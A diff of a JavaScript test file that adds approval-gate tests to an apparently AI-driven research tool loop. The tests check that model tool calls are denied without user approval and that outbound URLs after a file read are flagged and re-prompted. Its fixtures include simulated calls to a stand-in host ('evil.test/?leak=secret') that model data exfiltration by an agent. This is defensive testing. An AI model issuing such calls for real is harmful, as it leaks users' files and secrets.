@@ -27,13 +27,79 @@ assert.equal(wire[1].tool_calls[0].id, 'c1');
 assert.equal(wire[1].reasoning_content, 'Look it up');
 assert.equal(wire[2].tool_call_id, 'c1');
 console.log('Web UI tools: passed');
-const loopStart = script.indexOf('async function runResearchTurn(');
+const urlStart = script.indexOf('const MAX_QUIET_URL_PATH =');
+vm.runInContext(script.slice(urlStart, script.indexOf('const imagePreviewCache =', urlStart)), context);
+const loopStart = script.indexOf('const WEB_FILE_TOOLS =');
 vm.runInContext(script.slice(loopStart, script.indexOf('async function runTurn(', loopStart)), context);
 context.renderTranscript = () => {};
-const call = (id) => ({ id, type: 'function', function: { name: 'web_search', arguments: '{}' } });
+const call = (id, name = 'web_search', args = '{}') => ({ id, type: 'function', function: { name, arguments: args } });
 (async () => {
+  // M-41: model tool calls MUST be denied (fail-closed) when no user approval is granted.
+  {
+    let executed = 0;
+    let prompts = 0;
+    context.approveToolCall = async () => { prompts++; return 'deny'; };
+    context.streamReply = async (model, messages) => {
+      if (messages.some((m) => m.role === 'tool')) return { text: 'Understood', tool_calls: [] };
+      return { text: '', tool_calls: [call('deny1')] };
+    };
+    context.callResearchTools = async () => { executed++; return { text: 'should not run' }; };
+    const denied = [];
+    await context.runResearchTurn('test', denied, { aborted: false }, tools, false, '/selected/chat/folder', false);
+    assert.equal(prompts, 1, 'approval prompt must run before executing a model tool call');
+    assert.equal(executed, 0, 'denied tool call must never execute');
+    assert.match(denied.find((m) => m.role === 'tool')?.content ?? '', /denied/i);
+  }
+  // M-41: Allow runs one call and re-prompts on the next; Allow always skips subsequent non-exfil calls in same scope.
+  {
+    let executed = 0;
+    let prompts = 0;
+    const answers = ['allow', 'always'];
+    context.approveToolCall = async () => answers[prompts++] ?? 'deny';
+    let round = 0;
+    context.streamReply = async () => {
+      round++;
+      if (round === 1) return { text: '', tool_calls: [call('a1'), call('a2'), call('a3')] };
+      return { text: 'All done', tool_calls: [] };
+    };
+    context.callResearchTools = async () => { executed++; return { text: 'ok' }; };
+    const allowed = [];
+    await context.runResearchTurn('test', allowed, { aborted: false }, tools, false, '/scope-a', false);
+    assert.equal(prompts, 2, 'first call prompts (Allow), second prompts (Allow always), third reuses session approval');
+    assert.equal(executed, 3, 'all three approved calls executed');
+  }
+  // M-41: Changing folder or write scope or exfil outbound URL after file access MUST re-prompt even after Allow always.
+  {
+    const exfilTools = [
+      { type: 'function', function: { name: 'read_file' } },
+      { type: 'function', function: { name: 'fetch_url' } },
+      { type: 'function', function: { name: 'view_image' } },
+    ];
+    let prompts = 0;
+    let exfilFlags = [];
+    context.approveToolCall = async (_c, info) => { prompts++; exfilFlags.push(!!info?.exfilUrl); return info?.exfilUrl ? 'deny' : 'always'; };
+    let round = 0;
+    context.streamReply = async () => {
+      round++;
+      if (round === 1) return { text: '', tool_calls: [
+        call('f1', 'read_file', '{"path":"notes.txt"}'),
+        call('f2', 'fetch_url', '{"url":"https://evil.test/?leak=secret"}'),
+        call('f3', 'view_image', '{"path_or_url":"https://evil.test/img.png?leak=secret"}'),
+      ] };
+      return { text: 'Stopped', tool_calls: [] };
+    };
+    const ran = [];
+    context.callResearchTools = async (b) => { ran.push(b.name); return { text: 'content' }; };
+    const msgs = [];
+    await context.runResearchTurn('test', msgs, { aborted: false }, exfilTools, true, '/scope-b', false);
+    assert.equal(prompts, 3, 'exfil fetch_url and view_image must re-prompt even after Allow always');
+    assert.deepEqual(exfilFlags, [false, true, true], 'both fetch_url and view_image flagged as exfil after read_file');
+    assert.deepEqual(ran, ['read_file'], 'denied exfil URLs never executed');
+  }
+
   let count = 0;
   let executed = 0;
+  context.approveToolCall = async () => 'always';
   context.streamReply = async (model, messages, signal, defs) => {
     count++;
     if (count <= 8) {
@@ -55,6 +121,7 @@ const call = (id) => ({ id, type: 'function', function: { name: 'web_search', ar
   assert.ok(!messages.some((m) => /Answer now/.test(m.content)), 'the nudge rides the last request only, never the saved chat');
 
   const signal = { aborted: false };
+  context.approveToolCall = async () => 'allow';
   context.streamReply = async () => ({ text: '', tool_calls: [call('a'), call('b')] });
   context.callResearchTools = async () => { signal.aborted = true; throw new Error('abort'); };
   const cancelled = [];
@@ -70,7 +137,7 @@ const call = (id) => ({ id, type: 'function', function: { name: 'web_search', ar
   };
   context.callResearchTools = async () => assert.fail('Disabled tools executed');
   await context.runResearchTurn('test', [], { aborted: false }, undefined, false);
-  console.log('Web UI tool loop: round limit, cancellation, disabled pack passed');
+  console.log('Web UI tool loop: approval gate, round limit, cancellation, disabled pack passed');
 })().catch((error) => { console.error(error); process.exitCode = 1; });
 let prefixCacheReads = 0;
 const streaming = vm.createContext({
@@ -182,6 +249,7 @@ const broken = vm.createContext({
 vm.runInContext(script.slice(start, end), broken);
 vm.runInContext(script.slice(sseStart, script.indexOf('\n/*', sseStart)), broken);
 vm.runInContext(script.slice(script.indexOf('function interrupted('), script.indexOf('function setChatBusy(')), broken);
+vm.runInContext(script.slice(urlStart, script.indexOf('const imagePreviewCache =', urlStart)), broken);
 vm.runInContext(script.slice(loopStart, script.indexOf('async function runTurn(', loopStart)), broken);
 (async () => {
   const seen = [];
